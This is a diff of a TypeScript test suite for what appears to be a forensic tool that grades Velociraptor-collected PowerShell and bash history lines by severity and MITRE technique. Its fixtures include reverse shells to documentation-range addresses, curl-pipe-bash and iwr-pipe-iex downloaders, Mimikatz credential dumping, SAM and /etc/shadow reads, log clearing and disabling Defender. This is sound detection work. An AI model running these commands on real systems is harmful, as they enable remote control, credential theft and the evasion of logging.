@@ -3,14 +3,15 @@ import {
   parseVelociraptorJson,
   parseVelociraptorJsonProgress,
 } from "../../src/analysis/velociraptorImport.js";
+import { titleEnd } from "../../src/analysis/matchedRuleNote.js";
 import { correlateEvents } from "../../src/analysis/correlate.js";
 
 // Mirrors public/js/dashboard-text.js's splitEventTitle: the row's displayed TITLE is everything
-// before the first " - "; the rest collapses into the [details] panel. Tests below use this to
+// before the first " - " (or the last one before a Windows event ID, #4249); the rest collapses into the [details] panel. Tests below use this to
 // assert what an analyst actually sees on the row without expanding it — e.g. that the host
 // (already shown in its own chip) never leaks into the title.
 function splitEventTitle(desc: string): { title: string; rest: string } {
-  const i = desc.indexOf(" - ");
+  const i = titleEnd(desc);
   return i < 0 ? { title: desc, rest: "" } : { title: desc.slice(0, i), rest: desc.slice(i + 3) };
 }
 
@@ -4610,5 +4611,180 @@ describe("parseVelociraptorJson — a malware-family name in a verdict title esc
     "Filesystembc Handle Leak",
   ])("%s stays Medium — the family name is only an incidental substring", (title) => {
     expect(severityOf(title)).toBe("Medium");
+  });
+});
+
+// #4220: a command typed in a PowerShell console, collected with its history file.
+describe("parseVelociraptorJson — PowerShell console history lines", () => {
+  const ARTIFACT = "Windows.System.Powershell.PSReadline";
+  const row = (line: string, extra: object = {}) => ({
+    Stat: { Mtime: "2026-06-03T08:40:48Z" },
+    LineNum: 3,
+    Line: line,
+    Username: "jdoe",
+    OSPath:
+      "C:\\Users\\jdoe\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt",
+    ...extra,
+  });
+  const first = (rows: unknown, artifact?: string) =>
+    parseVelociraptorJson(JSON.stringify(rows), { artifact }).events[0];
+
+  it.each([
+    ["Invoke-Mimikatz -DumpCreds", "High"],
+    ["wevtutil cl Security", "High"],
+    ["reg save HKLM\\SAM C:\\Temp\\s.hiv", "High"],
+    ["Set-MpPreference -DisableRealtimeMonitoring $true", "High"],
+    ["(New-Object Net.WebClient).DownloadFile('http://203.0.113.5/a.bin','C:\\Temp\\a.bin')", "Medium"],
+    ["certutil -urlcache -split -f http://203.0.113.5/a.bin a.bin", "Medium"],
+    ["net user helper1 Example-Word-1 /add", "Medium"],
+    ["git add .", "Info"],
+  ])("grades %s %s", (line, severity) => {
+    expect(first([row(line, { _Source: ARTIFACT })]).severity).toBe(severity);
+  });
+
+  it("knows the row in every export shape", () => {
+    const line = "Invoke-Mimikatz";
+    const events = {
+      artifactMap: first({ [ARTIFACT]: [row(line)] }),
+      quickWins: first([row(line, { _Source: "Custom.Windows.System.Powershell.PSReadline.QuickWins" })]),
+      pathOnly: first([row(line)]),
+      fileName: first([{ LineNum: 3, Line: line, Username: "jdoe" }], ARTIFACT),
+    };
+    for (const [shape, e] of Object.entries(events)) {
+      expect(e.severity, shape).toBe("High");
+      expect(e.mitreTechniques, shape).toEqual(expect.arrayContaining(["T1003", "T1059.001"]));
+      expect(e.description, shape).toContain(line);
+    }
+  });
+
+  it("labels a discovery command and leaves it at Info", () => {
+    const e = first([row("whoami /all", { _Source: ARTIFACT })]);
+    expect(e.severity).toBe("Info");
+    expect(e.mitreTechniques).toContain("T1033");
+  });
+
+  it("leaves the uploaded file, and lines of other files, as they were", () => {
+    const upload = { ...row(""), Line: undefined, Upload: { Path: "a", Size: 10 } };
+    const others = [
+      { ...upload, _Source: `${ARTIFACT}/Upload` },
+      row("Invoke-Mimikatz", { _Source: "Custom.Lines", OSPath: "C:\\Temp\\notes.txt" }),
+      row("iex -S mix", { _Source: "Linux.Sys.BashHistory", OSPath: "/root/.bash_history" }),
+    ];
+    for (const r of others) {
+      expect(first([r]).severity).toBe("Info");
+      expect(first([r]).mitreTechniques ?? []).toEqual([]);
+    }
+  });
+});
+
+// #4229: a command typed in a Linux shell, collected with its history file.
+describe("parseVelociraptorJson — Linux shell history lines", () => {
+  const ARTIFACT = "Linux.Sys.BashHistory";
+  const SHELL = "bash -i >& /dev/tcp/203.0.113.5/4444 0>&1";
+  const row = (Line: string, extra: object = {}) => ({
+    Line,
+    OSPath: "/home/alice.example/.bash_history",
+    _Source: ARTIFACT,
+    ...extra,
+  });
+  const parse = (rows: unknown, artifact?: string) =>
+    parseVelociraptorJson(JSON.stringify(rows), { artifact }).events;
+
+  it.each([
+    [SHELL, "High", "T1059.004"],
+    ["curl http://203.0.113.5/a.sh | bash", "High", "T1105"],
+    ["cat /etc/shadow", "High", "T1003.008"],
+    ["history -c", "High", "T1070.003"],
+    ["crontab -e", "Medium", "T1053.003"],
+    ["wget http://203.0.113.5/a.bin", "Low", "T1105"],
+    [`: 1715688062:0;${SHELL}`, "High", "T1059.004"],
+  ])("grades %s %s with %s", (line, severity, technique) => {
+    const [e] = parse([row(line)]);
+    expect(e.severity).toBe(severity);
+    expect(e.mitreTechniques).toContain(technique);
+    expect(e.description).toBe(`Velociraptor [${ARTIFACT}] [alice.example]: ${line}`);
+  });
+
+  it("knows the row in every export shape", () => {
+    const bare = { Line: SHELL, OSPath: "/home/alice.example/.bash_history" };
+    const shapes = {
+      artifactMap: parse({ [ARTIFACT]: [bare] }),
+      fileName: parse([bare], ARTIFACT),
+      pathOnly: parse([bare]),
+      fullPath: parse([{ Line: SHELL, FullPath: "/home/alice.example/.zsh_history" }]),
+      macSession: parse([{ Line: SHELL, OSPath: "/Users/alice.example/.zsh_sessions/0A1B2C3D.history" }]),
+    };
+    for (const [shape, events] of Object.entries(shapes)) {
+      expect(events[0].severity, shape).toBe("High");
+      expect(events[0].description, shape).toContain(`[alice.example]: ${SHELL}`);
+    }
+    expect(shapes.pathOnly[0].description).toBe(`Velociraptor [alice.example]: ${SHELL}`);
+  });
+
+  it("labels a discovery command and leaves it at Info with its text unchanged", () => {
+    const [e] = parse([row("whoami")]);
+    expect(e.severity).toBe("Info");
+    expect(e.mitreTechniques).toContain("T1033");
+    expect(e.description).toBe(`Velociraptor [${ARTIFACT}]: whoami`);
+  });
+
+  it.each([
+    "/home/alice.example/.python_history",
+    "/home/alice.example/.mysql_history",
+    "/home/alice.example/.bashrc",
+    "/var/log/app.log",
+    undefined,
+  ])("leaves a line of %s as it was", (OSPath) => {
+    const [e] = parse([row(SHELL, { OSPath })]);
+    expect(e.severity).toBe("Info");
+    expect(e.mitreTechniques ?? []).toEqual([]);
+    expect(e.description).toBe(`Velociraptor [${ARTIFACT}]: ${SHELL}`);
+  });
+
+  it("keeps two addresses as two rows", () => {
+    const other = "bash -i >& /dev/tcp/198.51.100.77/4445 0>&1";
+    expect(parse([row(SHELL), row(other)]).map((e) => e.description)).toEqual([
+      expect.stringContaining("203.0.113.5"),
+      expect.stringContaining("198.51.100.77"),
+    ]);
+  });
+
+  it("keeps two accounts as two rows that name the account", () => {
+    const texts = parse([row(SHELL), row(SHELL, { OSPath: "/root/.bash_history" })]).map(
+      (e) => e.description,
+    );
+    expect(texts).toHaveLength(2);
+    expect(texts.join("\n")).toContain("[alice.example]: ");
+    expect(texts.join("\n")).toContain("[root]: ");
+  });
+
+  it("names no account when the path has none, and removes brackets from a name", () => {
+    const [service] = parse([row(SHELL, { OSPath: "/var/lib/example/.bash_history" })]);
+    expect(service.severity).toBe("High");
+    expect(service.description).toBe(`Velociraptor [${ARTIFACT}]: ${SHELL}`);
+    const [odd] = parse([row(SHELL, { OSPath: "/home/a.example]b[c/.bash_history" })]);
+    expect(odd.description).toBe(`Velociraptor [${ARTIFACT}] [a.examplebc]: ${SHELL}`);
+  });
+
+  it("puts the account after the artifact when the command holds the same characters", () => {
+    const line = 'x="[a]: b"; cat /etc/shadow';
+    expect(parse([row(line)])[0].description).toBe(`Velociraptor [${ARTIFACT}] [alice.example]: ${line}`);
+  });
+
+  it("counts the same line on one row, and still folds the time lines", () => {
+    expect(parse([row(SHELL), row(SHELL)])).toMatchObject([{ count: 2 }]);
+    expect(parse([row("#1715688062"), row("#1715691267")])).toMatchObject([{ severity: "Info", count: 2 }]);
+  });
+
+  it("keeps two addresses of a PowerShell history as two rows, with the text unchanged", () => {
+    const ps = (host: string) => ({
+      Line: `iwr http://${host}/a.ps1 | iex`,
+      OSPath: "C:\\Users\\alice\\ConsoleHost_history.txt",
+      _Source: "Windows.System.Powershell.PSReadline",
+    });
+    expect(parse([ps("203.0.113.5"), ps("198.51.100.77")]).map((e) => e.description)).toEqual([
+      "Velociraptor [Windows.System.Powershell.PSReadline]: iwr http://203.0.113.5/a.ps1 | iex",
+      "Velociraptor [Windows.System.Powershell.PSReadline]: iwr http://198.51.100.77/a.ps1 | iex",
+    ]);
   });
 });
